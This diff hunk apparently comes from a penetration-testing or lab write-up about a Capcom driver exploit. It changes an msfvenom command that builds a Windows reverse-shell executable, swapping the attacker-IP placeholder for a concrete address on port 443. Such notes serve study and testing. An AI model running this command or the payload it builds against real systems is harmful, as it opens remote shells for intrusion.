@@ -123,7 +123,7 @@ The `ExploitCapcom.exe` binary will automatically launch a new `cmd.exe` process
 ### EXPLOIT
 ```bash
 # 1. Generate a reverse shell executable (Attack Machine)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=443 -f exe -o revshell.exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=443 -f exe -o revshell.exe
 ```
 
 ```c
